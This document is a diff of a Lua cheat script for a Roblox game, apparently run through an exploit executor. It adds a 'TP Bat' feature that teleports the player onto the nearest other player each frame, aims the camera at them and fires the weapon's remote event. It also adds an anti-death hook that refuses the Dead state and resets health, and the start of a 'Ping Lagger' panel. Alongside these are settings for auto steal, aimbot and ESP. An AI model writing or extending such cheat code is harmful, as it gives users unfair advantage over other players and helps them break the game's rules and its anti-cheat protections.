-        unwalkEnabled = false; antiLagEnabled = false; potatoGraphicsEnabled = false; disablePotatoGraphics()
-        uiLocked = false
-        infJumpEnabled = false
+        unwalkEnabled = false; antiLagEnabled = false
+        uiLocked = false; mobileButtonsLocked = false
         CONFIG.AUTO_STEAL_ENABLED = false
-        dropMode = 1; fovEnabled = false
-        uiScaleValue = ORS_isPC() and ORS_PC_UI_SCALE or 90
-        autoStealScaleValue = 100
-        if pbFrame and pbFrame:FindFirstChild("AutoStealUIScale") then pbFrame.AutoStealUIScale.Scale = 1 end
-        AIMBOT_SPEED = 58
-        if mainUIScale then mainUIScale.Scale = uiScaleValue / 100 end
-        espEnabled = false; espBoxEnabled = false; espLineEnabled = false; hideButtonsEnabled = false
+        setAutoStealMode("75")
+        useVenixCarryEngine = false
+        MVPVenixCarry:stop()
+        MVPVenixCarry.softStealEnabled = false
+        MVPVenixCarry.softStealSpeed = 30
+        MVPVenixCarry.softStealRadius = 10
+        MVPUI.effects = true
+        if _G._rivalHubStealModeSetter then pcall(_G._rivalHubStealModeSetter, "V1") end
+        BAT_AIMBOT_SPEED = 55
+        BYPASS_AIMBOT_SPEED = BAT_AIMBOT_SPEED
+        if State then State.bypassBatSpeed = BYPASS_AIMBOT_SPEED end
+        dropMode = 1; stretchEnabled = false; stretchFOV = 120
+        uiScaleValue = 90
+        if MVPUI.fit then MVPUI.fit() end
+        if pbScale then pbScale.Scale = 1 end
+        espEnabled = false; espLineEnabled = false; vividGraphicsEnabled = false; hideButtonsEnabled = false
         bodyLockEnabled = false; bodyLockRange = 20
+        backgroundIndex = 1; backgroundImageTransparency = 0; backgroundMode = "Background 1"
         floatingButtonScale = 1
-        currentAnimPack = "OFF"; stopAnimPack()
-        pcall(setBodyType, "OFF")
-        if bodyTypeSelectorLabel then bodyTypeSelectorLabel.Text = "OFF" end
-        pcall(setCosmetic, "OFF")
-        currentColorTheme = "Silver"; selectedColor = COLOR_THEMES["Silver"]
-        if main then main.Position = UDim2.new(0, 20, 0, 48); mainOriginalPosition = main.Position end
+        currentAnimPack = "Off"; stopAnimPack()
+        currentOutfitIndex = 1
+        pcall(VX7A.stop)
+        currentColorTheme = "Blue"; selectedColor = COLOR_THEMES["Blue"]
+        currentRivalTitleTheme = "Blue"
+        applyRivalTitleTheme("Blue")
+        if main then main.Position = UDim2.new(0, 20, 0, 2); _G.__RivalHubMainOriginalPos = main.Position end
         for key, val in pairs(DEFAULT_KB) do
             if KB[key] then KB[key].kb = val.kb; KB[key].gp = val.gp end
         end
@@ -5643,902 +7816,1986 @@ function resetToFactoryDefaults()
         _lastSavedJSON = nil
     end)
     _isResetting = false
-        if ok then saveAllSettings(true) end
+    if not ok then warn("[resetToFactoryDefaults]", err) end
+    if ok then saveAllSettings(true) end
     return ok
 end
 
 function updateProgressBarVisibility()
-    if pbFrame then pbFrame.Visible = CONFIG.AUTO_STEAL_ENABLED end
+    -- La barra solo se muestra mientras Auto Steal está activado.
+    if pbFrame then
+        pbFrame.Visible = CONFIG and CONFIG.AUTO_STEAL_ENABLED == true
+    end
 end
 
-function getDefaultButtonPosition(btnName)
-    local BTN_W, BTN_H = 54, 46
-    local SCALE = math.max(0.75, floatingButtonScale or 1)
-    local W, H = BTN_W * SCALE, BTN_H * SCALE
-    local GAP = 10 * SCALE
-    local layout = {
-        InstaReset = {2, 0}, DropBR = {1, 0}, AutoLeft = {0, 0},
-        AutoBat = {1, 1}, AutoRight = {0, 1},
-        TpDown = {1, 2}, Carry = {0, 2},
-        Lagger1 = {1, 3}, Lagger2 = {0, 3},
-    }
-    local cell = layout[btnName] or {1, 0}
-    local col, row = cell[1], cell[2]
+function applyShimmerToText(obj, speed, baseColor)
+    speed = speed or 0.8
+    local color = baseColor or Color3.fromRGB(215, 215, 225)
+    local grad = Instance.new("UIGradient", obj)
+    grad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, color),
+        ColorSequenceKeypoint.new(0.3, color:Lerp(Color3.new(0.15,0.15,0.15), 0.25)),
+        ColorSequenceKeypoint.new(0.5, color:Lerp(Color3.new(1,1,1), 0.55)),
+        ColorSequenceKeypoint.new(0.7, color:Lerp(Color3.new(0.15,0.15,0.15), 0.25)),
+        ColorSequenceKeypoint.new(1, color),
+    })
+    grad.Rotation = 45
+    grad.Offset = Vector2.new(0,0)
+    task.spawn(function()
+        local t = 0
+        while grad and grad.Parent do
+            t = t + 0.02
+            grad.Offset = Vector2.new(math.sin(t * speed) * 0.4, 0)
+            grad.Color = ColorSequence.new({
+                ColorSequenceKeypoint.new(0.00, color),
+                ColorSequenceKeypoint.new(0.30, color:Lerp(Color3.new(0.15,0.15,0.15), 0.25)),
+                ColorSequenceKeypoint.new(0.50, color:Lerp(Color3.new(1,1,1), 0.55)),
+                ColorSequenceKeypoint.new(0.70, color:Lerp(Color3.new(0.15,0.15,0.15), 0.25)),
+                ColorSequenceKeypoint.new(1.00, color),
+            })
+            task.wait(0.04)
+        end
+    end)
+    return grad
+end
+
+function getDefaultButtonPosition(name)
+    local map = {DropBR = 0, AutoLeft = 1, AutoBat = 2, AutoRight = 3, TpDown = 4, InstantReset = 5, Carry = 6, Lagger1 = 7, Lagger2 = 8, BatV2 = 9, BatBypassV2 = 10, Float = 11}
+    local index = map[name] or 0
     local cam = Workspace.CurrentCamera
-    local vp = (cam and cam.ViewportSize) or Vector2.new(800, 600)
-    local gridWidth = 3 * W + 2 * GAP
-    local gridHeight = 4 * H + 3 * GAP
-    local yStart = math.max(8, (vp.Y - gridHeight) * 0.5)
-    local x = vp.X - ((col + 1) * W + col * GAP + 12)
-    local y = yStart + row * (H + GAP)
-    return x, y
+    local size = cam and cam.ViewportSize or Vector2.new(844, 390)
+    local spacingX = 128 * floatingButtonScale + 8
+    local spacingY = 34 * floatingButtonScale + 8
+    local startX = math.max(8, size.X - spacingX * 3 - 18)
+    local startY = math.max(110, size.Y - spacingY * 3 - 96)
+    return startX + index % 3 * spacingX, startY + _floor(index / 3) * spacingY
 end
 
-do
-
-    local state = {
-        busy = false, busyAt = 0,
-        token = 0,
-        cameraConn = nil, cameraHeld = false, cameraHeldAt = 0,
-        speed = 1000000,
-        wantAntiDie = nil,
-    }
-
-    local HOLD_TIME   = 1.5
-    local FALLBACK    = 1.2
-    local WAIT_RESPAWN = 8
-
-    local function suspendGuards()
-        if _antiDieEnabled then
-            state.wantAntiDie = true
-            pcall(function() _antiDieSetEnabled(false) end)
-        end
-        if AntiDieModule and AntiDieModule.enabled then
-            state.wantAntiDie = true
-            pcall(function() AntiDieModule.stop() end)
-        end
+local function tpBatDisconnectAntiDie()
+    for _, conn in ipairs(TPBatState.antiDieConnections) do
+        pcall(function() conn:Disconnect() end)
     end
+    TPBatState.antiDieConnections = {}
+end
 
-    local function restoreGuards()
-        if state.wantAntiDie then
-            state.wantAntiDie = nil
-            pcall(function()
-                antiDieEnabled = true
-                if AntiDieModule then AntiDieModule.start() end
-                if _antiDieSetEnabled then _antiDieSetEnabled(true) end
-            end)
-        end
-    end
-
-    local function holdCamera(oldChar)
-        local cam = workspace.CurrentCamera
-        if not cam then return end
-        if state.cameraHeld and (os.clock() - (state.cameraHeldAt or 0)) < 5 then return end
-        state.cameraHeld = true
-        state.cameraHeldAt = os.clock()
-        local heldCFrame, heldFocus = cam.CFrame, cam.Focus
-
-        pcall(function()
-            cam.CameraType = Enum.CameraType.Scriptable
-            cam.CFrame = heldCFrame
-            cam.Focus = heldFocus
-        end)
-
-        state.cameraConn = hubConnect(RunService.RenderStepped, function()
-            if workspace.CurrentCamera ~= cam then return end
-            cam.CameraType = Enum.CameraType.Scriptable
-            cam.CFrame = heldCFrame
-            cam.Focus = heldFocus
-        end)
-
-        hubSpawn(function()
-            local elapsed = 0
-            while LP.Character == oldChar and elapsed < 3 do
-                elapsed = elapsed + task.wait()
-            end
-            if state.cameraConn then
-                pcall(function() state.cameraConn:Disconnect() end)
-                state.cameraConn = nil
-            end
-            state.cameraHeld = false
-            local newCam = workspace.CurrentCamera or cam
-            if newCam then
-                pcall(function()
-                    newCam.CameraType = Enum.CameraType.Custom
-                    local newChar = LP.Character
-                    local hum = newChar and newChar:FindFirstChildOfClass("Humanoid")
-                    if hum then newCam.CameraSubject = hum end
+local function tpBatHookAntiDie(character)
+    tpBatDisconnectAntiDie()
+    if not TPBatState.enabled or not character then return end
+    local humanoid = character:FindFirstChildOfClass("Humanoid")
+    if not humanoid then return end
+    pcall(function()
+        humanoid.BreakJointsOnDeath = false
+        humanoid:SetStateEnabled(Enum.HumanoidStateType.Dead, false)
+        humanoid:SetStateEnabled(Enum.HumanoidStateType.Dying, false)
+    end)
+    local _antiDieCooldown = false
+    table.insert(TPBatState.antiDieConnections,
+        humanoid:GetPropertyChangedSignal("Health"):Connect(function()
+            if _antiDieCooldown then return end
+            if TPBatState.enabled and humanoid.Parent and humanoid.Health <= 0 then
+                _antiDieCooldown = true
+                task.defer(function()
+                    pcall(function()
+                        if humanoid and humanoid.Parent then
+                            humanoid.Health = humanoid.MaxHealth
+                            humanoid:ChangeState(Enum.HumanoidStateType.Running)
+                        end
+                    end)
+                    task.wait(0.5)
+                    _antiDieCooldown = false
                 end)
             end
         end)
+    )
+end
+
+local function tpBatFindBat()
+    local character = LP.Character
+    if not character then return nil end
+    local function isBat(tool)
+        if not tool:IsA("Tool") then return false end
+        local name = tool.Name:lower()
+        return name:find("bat") ~= nil or name:find("slap") ~= nil
     end
-
-    local function flingUp(character)
-        local root = character and character:FindFirstChild("HumanoidRootPart")
-        if not (root and root:IsA("BasePart")) then return false end
-        local hum = character:FindFirstChildOfClass("Humanoid")
-        if hum then
-            pcall(function()
-                hum:SetStateEnabled(Enum.HumanoidStateType.Dead, true)
-                hum.BreakJointsOnDeath = true
-                hum.PlatformStand = true
-                hum:ChangeState(Enum.HumanoidStateType.Freefall)
-            end)
-        end
-        local vel = Vector3.new(0, math.clamp(state.speed, 1000, 10000000), 0)
-        local function pulse()
-            if not root.Parent then return false end
-            return pcall(function()
-                root.AssemblyAngularVelocity = Vector3.zero
-                root.AssemblyLinearVelocity = vel
-            end)
-        end
-        if not pulse() then return false end
-        hubSpawn(function()
-            local elapsed = 0
-            while elapsed < HOLD_TIME do
-                elapsed = elapsed + RunService.Heartbeat:Wait()
-                if not root.Parent then return end
-                if LP.Character ~= character then return end
-                pulse()
-            end
-        end)
-        return true
+    for _, child in ipairs(character:GetChildren()) do
+        if isBat(child) then return child end
     end
-
-    local function hardKill(character)
-        local hum = character and character:FindFirstChildOfClass("Humanoid")
-        if not hum then return end
-        pcall(function()
-            hum.PlatformStand = false
-            hum:SetStateEnabled(Enum.HumanoidStateType.Dead, true)
-            hum:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, true)
-            hum:SetStateEnabled(Enum.HumanoidStateType.FallingDown, true)
-            hum.BreakJointsOnDeath = true
-            if hum.MaxHealth == math.huge or hum.MaxHealth <= 0 then hum.MaxHealth = 100 end
-            hum.Health = 0
-        end)
-        pcall(function() character:BreakJoints() end)
-    end
-
-    local function doReset()
-        local character = LP.Character
-        local hum = character and character:FindFirstChildOfClass("Humanoid")
-        local root = character and character:FindFirstChild("HumanoidRootPart")
-        if not (character and hum and root and root:IsA("BasePart")) then
-            return
+    local backpack = LP:FindFirstChildOfClass("Backpack")
+    if not backpack then return nil end
+    for _, child in ipairs(backpack:GetChildren()) do
+        if isBat(child) then
+            local humanoid = character:FindFirstChildOfClass("Humanoid")
+            if humanoid then
+                pcall(function() humanoid:EquipTool(child) end)
+            end
+            return child
         end
-        if state.busy and (os.clock() - (state.busyAt or 0)) < 5 then return end
+    end
+    return nil
+end
 
-        state.busy = true
-        state.busyAt = os.clock()
-        state.token = (state.token or 0) + 1
-        local myToken = state.token
+local function tpBatSwing()
+    if TPBatState.hitCooldown then return end
+    TPBatState.hitCooldown = true
+    pcall(function()
+        local bat = tpBatFindBat()
+        if not bat then return end
+        bat:Activate()
+        local ev = bat:FindFirstChildWhichIsA("RemoteEvent", true)
+        if ev then pcall(function() ev:FireServer() end) end
+    end)
+    task.delay(0.05, function()
+        TPBatState.hitCooldown = false
+    end)
+end
 
-        suspendGuards()
+local function tpBatTick()
+    if not TPBatState.enabled then return end
+    local character = LP.Character
+    if not character then return end
+    local root = character:FindFirstChild("HumanoidRootPart")
+    local humanoid = character:FindFirstChildOfClass("Humanoid")
+    if not root or not humanoid or humanoid.Health <= 0 then return end
 
-        hubSpawn(function()
-            holdCamera(character)
-
-            if not flingUp(character) then
-                hardKill(character)
-            end
-
-            local elapsed = 0
-            while LP.Character == character and elapsed < FALLBACK do
-                elapsed = elapsed + task.wait()
-            end
-            if LP.Character == character then
-                local hum2 = character:FindFirstChildOfClass("Humanoid")
-                if hum2 and hum2.Health > 0 then
-                    hardKill(character)
+    local closestPlayer, closestDistance = nil, math.huge
+    for _, player in ipairs(Players:GetPlayers()) do
+        if player ~= LP and player.Character then
+            local targetRoot = player.Character:FindFirstChild("HumanoidRootPart")
+            local targetHumanoid = player.Character:FindFirstChildOfClass("Humanoid")
+            if targetRoot and targetHumanoid and targetHumanoid.Health > 0 then
+                local distance = (root.Position - targetRoot.Position).Magnitude
+                if distance < closestDistance then
+                    closestDistance = distance
+                    closestPlayer = player
                 end
             end
+        end
+    end
 
-            local waited = 0
-            while LP.Character == character and waited < WAIT_RESPAWN do
-                waited = waited + task.wait()
+    if not closestPlayer or closestDistance > 100 then return end
+    local targetRoot = closestPlayer.Character:FindFirstChild("HumanoidRootPart")
+    if not targetRoot then return end
+
+    -- TP suave con Lerp + zerear velocidad en cada frame para no salir volando
+    local targetPos = targetRoot.Position + Vector3.new(0, 0.9, 0)
+    if closestDistance > 5 then
+        root.CFrame = CFrame.new(targetPos, targetRoot.Position)
+    elseif closestDistance > 2 then
+        root.CFrame = CFrame.new(root.Position:Lerp(targetPos, 0.35), targetRoot.Position)
+    end
+
+    pcall(function()
+        root.AssemblyLinearVelocity = Vector3.zero
+        root.AssemblyAngularVelocity = Vector3.zero
+    end)
+
+    local cam = workspace.CurrentCamera
+    if cam then
+        cam.CFrame = CFrame.new(cam.CFrame.Position, targetRoot.Position + Vector3.new(0, 0.5, 0))
+    end
+
+    tpBatSwing()
+end
+
+function tpBatSetEnabled(value)
+    TPBatState.enabled = value == true
+    if TPBatState.enabled then
+        tpBatHookAntiDie(LP.Character)
+        if TPBatState.connection then
+            TPBatState.connection:Disconnect()
+            TPBatState.connection = nil
+        end
+        TPBatState.connection = RunService.Heartbeat:Connect(tpBatTick)
+    else
+        if TPBatState.connection then
+            TPBatState.connection:Disconnect()
+            TPBatState.connection = nil
+        end
+        tpBatDisconnectAntiDie()
+        local character = LP.Character
+        local root = character and character:FindFirstChild("HumanoidRootPart")
+        if root then
+            pcall(function()
+                if root.SetNetworkOwner then root:SetNetworkOwner(LP) end
+            end)
+        end
+    end
+end
+
+LP.CharacterAdded:Connect(function(character)
+    if TPBatState.enabled then
+        task.wait(0.1)
+        tpBatHookAntiDie(character)
+    end
+end)
+
+
+local _MVPPingLaggerScreen = nil
+function openMVPPingLagger()
+    if _MVPPingLaggerScreen and _MVPPingLaggerScreen.Parent then
+        local existingMain = _MVPPingLaggerScreen:FindFirstChild("MainFrame")
+        if existingMain then existingMain.Visible = true end
+        return _MVPPingLaggerScreen
+    end
+    -- Galaxy Ping Lagger integrado en MVP
+    -- PC + Controller keybind | Customizable | Auto-save | Auto Brainrot Detection | Modos LOW/MED/HIGH
+
+    local UserInputService = game:GetService("UserInputService")
+    local TweenService     = game:GetService("TweenService")
+    local HttpService      = game:GetService("HttpService")
+    local Players          = game:GetService("Players")
+    local RunService       = game:GetService("RunService")
+
+    local plr              = Players.LocalPlayer
+    local plrGui           = plr:WaitForChild("PlayerGui")
+
+    -- ══════════════════════════════════════════════════════════════════════
+    -- CONFIG & SAVE
+    -- ══════════════════════════════════════════════════════════════════════
+    local CONFIG_FILE = "MVPPingLagger_Config.json"
+
+    local DEFAULT_CFG = {
+        power         = 100000,
+        interval      = 0.125,
+        keybindKb     = "F",
+        keybindGp     = "ButtonR2",
+        autoBrainrot  = true,
+        mode          = "LOW",
+    }
+
+    local MODES = {
+        LOW  = { power = 100000, interval = 0.125  },
+        MED  = { power = 100000, interval = 0.12   },
+        HIGH = { power = 100000, interval = 0.0125 },
+    }
+
+    local cfg = {
+        power         = DEFAULT_CFG.power,
+        interval      = DEFAULT_CFG.interval,
+        keybindKb     = DEFAULT_CFG.keybindKb,
+        keybindGp     = DEFAULT_CFG.keybindGp,
+        autoBrainrot  = DEFAULT_CFG.autoBrainrot,
+        mode          = DEFAULT_CFG.mode,
+    }
+
+    local function resolveKb(name)
+        if not name or name == "" or name == "None" then return nil end
+        local ok, val = pcall(function() return Enum.KeyCode[name] end)
+        return (ok and val) or nil
+    end
+
+    local function saveConfig()
+        local ok, encoded = pcall(function() return HttpService:JSONEncode(cfg) end)
+        if ok and encoded and writefile then
+            pcall(writefile, CONFIG_FILE, encoded)
+        end
+    end
+
+    local function loadConfig()
+        if not (isfile and readfile and isfile(CONFIG_FILE)) then return end
+        local ok, data = pcall(function() return HttpService:JSONDecode(readfile(CONFIG_FILE)) end)
+        if not ok or type(data) ~= "table" then return end
+
+        cfg.power         = tonumber(data.power) or DEFAULT_CFG.power
+        cfg.interval      = tonumber(data.interval) or DEFAULT_CFG.interval
+        cfg.keybindKb     = type(data.keybindKb) == "string" and data.keybindKb or DEFAULT_CFG.keybindKb
+        cfg.keybindGp     = type(data.keybindGp) == "string" and data.keybindGp or DEFAULT_CFG.keybindGp
+        cfg.autoBrainrot  = type(data.autoBrainrot) == "boolean" and data.autoBrainrot or DEFAULT_CFG.autoBrainrot
+        cfg.mode          = type(data.mode) == "string" and MODES[data.mode] and data.mode or DEFAULT_CFG.mode
+
+        local m = MODES[cfg.mode]
+        if m then
+            cfg.power    = m.power
+            cfg.interval = m.interval
+        end
+    end
+
+    loadConfig()
+
+    local active            = false
+    local listeningFor      = nil
+    local remote            = nil
+    local brainrotMode      = false
+    local lastBrainrotState = false
+    local manualOverride    = false
+
+    -- ══════════════════════════════════════════════════════════════════════
+    -- COLOURS (transparente, igual que el MVP)
+    -- ══════════════════════════════════════════════════════════════════════
+    local C = {
+        bg      = Color3.fromRGB(5,   5,   5),
+        panel   = Color3.fromRGB(9,   9,   9),
+        card    = Color3.fromRGB(16, 16, 16),
+        purple1 = Color3.fromRGB(35, 35, 35),
+        purple2 = Color3.fromRGB(65, 65, 65),
+        purple3 = Color3.fromRGB(225,225,225),
+        glow    = Color3.fromRGB(85, 85, 85),
+        white   = Color3.fromRGB(245,245,245),
+        dim     = Color3.fromRGB(150,150,150),
+        green   = Color3.fromRGB(100,255, 160),
+        yellow  = Color3.fromRGB(255, 220, 60),
+        red     = Color3.fromRGB(255,100, 120),
+        waiting = Color3.fromRGB(255, 190,  50),
+        inputBg = Color3.fromRGB(12, 12, 12),
+        discord = Color3.fromRGB(120, 160, 255),
+    }
+
+    local T = {
+        bg      = 0.72,
+        panel   = 0.72,
+        card    = 0.72,
+        header  = 0.72,
+        inputBg = 0.72,
+    }
+
+    local MODE_TEXT_COLORS = {
+        LOW  = Color3.fromRGB(80, 230, 120),
+        MED  = Color3.fromRGB(255, 210, 60),
+        HIGH = Color3.fromRGB(255, 80, 100),
+    }
+
+    -- ══════════════════════════════════════════════════════════════════════
+    -- DESTROY OLD GUI
+    -- ══════════════════════════════════════════════════════════════════════
+    for _, kid in pairs(plrGui:GetChildren()) do
+        if kid.Name == "MVPPingLaggerGui" then kid:Destroy() end
+    end
+
+    local screen = Instance.new("ScreenGui")
+    screen.Name         = "MVPPingLaggerGui"
+    screen.ResetOnSpawn = false
+    screen.DisplayOrder = 15
+    screen.Parent       = plrGui
+
+    -- ══════════════════════════════════════════════════════════════════════
+    -- HELPERS
+    -- ══════════════════════════════════════════════════════════════════════
+    local function applyGradient(parent, c1, c2, rotation)
+        local g = Instance.new("UIGradient", parent)
+        g.Color    = ColorSequence.new({ ColorSequenceKeypoint.new(0,c1), ColorSequenceKeypoint.new(1,c2) })
+        g.Rotation = rotation or 135
+        return g
+    end
+
+    local function tw(obj, props, t)
+        TweenService:Create(obj,
+            TweenInfo.new(t or 0.15, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+            props):Play()
+    end
+
+    local function makeDraggable(frame)
+        local dragging, dragStart, startPos
+        frame.InputBegan:Connect(function(i)
+            if i.UserInputType == Enum.UserInputType.MouseButton1
+            or i.UserInputType == Enum.UserInputType.Touch then
+                dragging  = true
+                dragStart = i.Position
+                startPos  = frame.Position
+                i.Changed:Connect(function()
+                    if i.UserInputState == Enum.UserInputState.End then dragging = false end
+                end)
             end
-
-            if state.token ~= myToken then return end
-            state.busy = false
-            restoreGuards()
+        end)
+        frame.InputChanged:Connect(function(i)
+            if dragging and (i.UserInputType == Enum.UserInputType.MouseMovement
+                          or i.UserInputType == Enum.UserInputType.Touch) then
+                local d = i.Position - dragStart
+                frame.Position = UDim2.new(
+                    startPos.X.Scale, startPos.X.Offset + d.X,
+                    startPos.Y.Scale, startPos.Y.Offset + d.Y)
+            end
         end)
     end
 
-    hubConnect(RunService.Heartbeat, function()
-        if not state.wantAntiDie then return end
-        if state.busy and (os.clock() - (state.busyAt or 0)) < 10 then
-            if _antiDieEnabled then pcall(function() _antiDieSetEnabled(false) end) end
-            if AntiDieModule and AntiDieModule.enabled then pcall(function() AntiDieModule.stop() end) end
+    local function isGamepad(kc)
+        local n = kc.Name
+        return n:sub(1,6)=="Button" or n:sub(1,10)=="Thumbstick"
+            or n:sub(1,4)=="DPad" or n=="ButtonSelect" or n=="ButtonStart"
+    end
+
+    local BLACKLISTED = {
+        [Enum.KeyCode.Escape]      = true,
+        [Enum.KeyCode.LeftControl] = true,
+        [Enum.KeyCode.Unknown]     = true,
+    }
+
+    -- ══════════════════════════════════════════════════════════════════════
+    -- MAIN WINDOW
+    -- ══════════════════════════════════════════════════════════════════════
+    local MAIN_W, MAIN_H = 210, 130
+
+    local mainFrame = Instance.new("Frame")
+    mainFrame.Name             = "MainFrame"
+    mainFrame.Size             = UDim2.new(0, MAIN_W, 0, MAIN_H)
+    mainFrame.Position         = UDim2.new(0.5, -MAIN_W/2, 0.5, -MAIN_H/2)
+    mainFrame.BackgroundColor3 = C.bg
+    mainFrame.BackgroundTransparency = T.bg
+    mainFrame.BorderSizePixel  = 0
+    mainFrame.Active           = true
+    mainFrame.ClipsDescendants = false
+    mainFrame.Parent           = screen
+    Instance.new("UICorner", mainFrame).CornerRadius = UDim.new(0, 12)
+    applyGradient(mainFrame, C.bg, Color3.fromRGB(12,12,12), 160)
+
+    local mainStroke = Instance.new("UIStroke", mainFrame)
+    mainStroke.Color        = C.purple1
+    mainStroke.Thickness    = 1.5
+    mainStroke.Transparency = 0.35
+
+    makeDraggable(mainFrame)
+
+    -- Header
+    local header = Instance.new("Frame", mainFrame)
+    header.Size             = UDim2.new(1,0,0,32)
+    header.BackgroundColor3 = C.purple1
+    header.BackgroundTransparency = T.header
+    header.BorderSizePixel  = 0
+    header.ZIndex           = 2
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0,12)
+    applyGradient(header, C.purple1, C.purple2, 135)
+
+    local headerFill = Instance.new("Frame", mainFrame)
+    headerFill.Size             = UDim2.new(1,0,0,8)
+    headerFill.Position         = UDim2.new(0,0,0,24)
+    headerFill.BackgroundColor3 = C.purple1
+    headerFill.BackgroundTransparency = T.header
+    headerFill.BorderSizePixel  = 0
+    headerFill.ZIndex           = 2
+    applyGradient(headerFill, C.purple1, C.purple2, 135)
+
+    local titleLbl = Instance.new("TextLabel", header)
+    titleLbl.Size               = UDim2.new(1,-70,1,0)
+    titleLbl.Position           = UDim2.new(0,10,0,0)
+    titleLbl.BackgroundTransparency = 1
+    titleLbl.Text               = "MVP PING LAGGER"
+    titleLbl.TextColor3         = C.white
+    titleLbl.Font               = Enum.Font.GothamBlack
+    titleLbl.TextSize           = 9
+    titleLbl.TextXAlignment     = Enum.TextXAlignment.Left
+    titleLbl.ZIndex             = 3
+
+    -- Status pill
+    local statusPill = Instance.new("Frame", header)
+    statusPill.Size             = UDim2.new(0,40,0,16)
+    statusPill.Position         = UDim2.new(1,-82,0.5,-8)
+    statusPill.BackgroundColor3 = Color3.fromRGB(24,24,24)
+    statusPill.BackgroundTransparency = 0.15
+    statusPill.BorderSizePixel  = 0
+    statusPill.ZIndex           = 3
+    Instance.new("UICorner", statusPill).CornerRadius = UDim.new(1,0)
+
+    local statusLbl = Instance.new("TextLabel", statusPill)
+    statusLbl.Size              = UDim2.new(1,0,1,0)
+    statusLbl.BackgroundTransparency = 1
+    statusLbl.Text              = "OFF"
+    statusLbl.TextColor3        = C.red
+    statusLbl.Font              = Enum.Font.GothamBlack
+    statusLbl.TextSize          = 8
+    statusLbl.ZIndex            = 4
+
+    -- Settings emoji button
+    local settingsEmojiBtn = Instance.new("TextButton", header)
+    settingsEmojiBtn.Size             = UDim2.new(0,24,0,24)
+    settingsEmojiBtn.Position         = UDim2.new(1,-28,0.5,-12)
+    settingsEmojiBtn.BackgroundColor3 = Color3.fromRGB(24,24,24)
+    settingsEmojiBtn.BackgroundTransparency = 0.15
+    settingsEmojiBtn.BorderSizePixel  = 0
+    settingsEmojiBtn.AutoButtonColor  = false
+    settingsEmojiBtn.Text             = "⚙️"
+    settingsEmojiBtn.TextColor3       = C.white
+    settingsEmojiBtn.Font             = Enum.Font.GothamBlack
+    settingsEmojiBtn.TextSize         = 14
+    settingsEmojiBtn.ZIndex           = 23
+    Instance.new("UICorner", settingsEmojiBtn).CornerRadius = UDim.new(0,6)
+    settingsEmojiBtn.MouseEnter:Connect(function()
+        tw(settingsEmojiBtn,{BackgroundColor3=C.purple1},0.1)
+    end)
+    settingsEmojiBtn.MouseLeave:Connect(function()
+        tw(settingsEmojiBtn,{BackgroundColor3=Color3.fromRGB(24,24,24)},0.1)
+    end)
+
+    -- Activate button
+    local activateBtn = Instance.new("TextButton", mainFrame)
+    activateBtn.Size             = UDim2.new(1,-16,0,28)
+    activateBtn.Position         = UDim2.new(0,8,0,38)
+    activateBtn.BackgroundColor3 = C.card
+    activateBtn.BackgroundTransparency = T.card
+    activateBtn.BorderSizePixel  = 0
+    activateBtn.AutoButtonColor  = false
+    activateBtn.Text             = ""
+    activateBtn.ZIndex           = 3
+    Instance.new("UICorner", activateBtn).CornerRadius = UDim.new(0,8)
+    local activateGrad = applyGradient(activateBtn, C.purple1, C.purple2, 135)
+
+    local activateStroke = Instance.new("UIStroke", activateBtn)
+    activateStroke.Color        = C.purple3
+    activateStroke.Thickness    = 1.2
+    activateStroke.Transparency = 0.4
+
+    local activateLbl = Instance.new("TextLabel", activateBtn)
+    activateLbl.Size            = UDim2.new(1,0,1,0)
+    activateLbl.BackgroundTransparency = 1
+    activateLbl.Text            = "ACTIVATE"
+    activateLbl.TextColor3      = C.white
+    activateLbl.Font            = Enum.Font.GothamBlack
+    activateLbl.TextSize        = 11
+    activateLbl.ZIndex          = 5
+
+    -- ══════════════════════════════════════════════════════════════════════
+    -- MODE (LOW / MED / HIGH)
+    -- ══════════════════════════════════════════════════════════════════════
+    local modeRow = Instance.new("Frame", mainFrame)
+    modeRow.Size             = UDim2.new(1,-16,0,22)
+    modeRow.Position         = UDim2.new(0,8,0,72)
+    modeRow.BackgroundColor3 = C.card
+    modeRow.BackgroundTransparency = T.card
+    modeRow.BorderSizePixel  = 0
+    modeRow.ZIndex           = 3
+    Instance.new("UICorner", modeRow).CornerRadius = UDim.new(0,7)
+    local modeRowStroke = Instance.new("UIStroke", modeRow)
+    modeRowStroke.Color = C.glow
+    modeRowStroke.Thickness = 1
+    modeRowStroke.Transparency = 0.5
+
+    local modeButtons = {}
+    local modeList = {"LOW", "MED", "HIGH"}
+    local modeBtnW = (MAIN_W - 16 - 8) / 3
+
+    local function refreshModeButtons()
+        for name, btn in pairs(modeButtons) do
+            if cfg.mode == name then
+                btn.TextColor3 = MODE_TEXT_COLORS[name]
+            else
+                btn.TextColor3 = C.dim
+            end
+        end
+    end
+
+    for i, name in ipairs(modeList) do
+        local btn = Instance.new("TextButton", modeRow)
+        btn.Size             = UDim2.new(0, modeBtnW - 4, 0, 18)
+        btn.Position         = UDim2.new(0, 4 + (i-1) * (modeBtnW - 4) + (i-1) * 2, 0.5, -9)
+        btn.BackgroundColor3 = Color3.fromRGB(20,20,20)
+        btn.BackgroundTransparency = 0.4
+        btn.BorderSizePixel  = 0
+        btn.AutoButtonColor  = false
+        btn.Text             = name
+        btn.TextColor3       = C.dim
+        btn.Font             = Enum.Font.GothamBold
+        btn.TextSize         = 9
+        btn.ZIndex           = 4
+        Instance.new("UICorner", btn).CornerRadius = UDim.new(0,5)
+
+        btn.MouseButton1Click:Connect(function()
+            cfg.mode = name
+            local m = MODES[name]
+            if m then
+                cfg.power    = m.power
+                cfg.interval = m.interval
+            end
+            refreshModeButtons()
+            saveConfig()
+        end)
+
+        modeButtons[name] = btn
+    end
+
+    refreshModeButtons()
+
+    -- ══════════════════════════════════════════════════════════════════════
+    -- SETTINGS PANEL
+    -- ══════════════════════════════════════════════════════════════════════
+    local SET_W, SET_H = 220, 340
+
+    local settingsFrame = Instance.new("Frame")
+    settingsFrame.Name             = "SettingsPanel"
+    settingsFrame.Size             = UDim2.new(0,SET_W,0,SET_H)
+    settingsFrame.Position         = UDim2.new(0.5,-SET_W/2,0.5,60)
+    settingsFrame.BackgroundColor3 = C.panel
+    settingsFrame.BackgroundTransparency = T.panel
+    settingsFrame.BorderSizePixel  = 0
+    settingsFrame.Active           = true
+    settingsFrame.ClipsDescendants = true
+    settingsFrame.Visible          = false
+    settingsFrame.ZIndex           = 20
+    settingsFrame.Parent           = screen
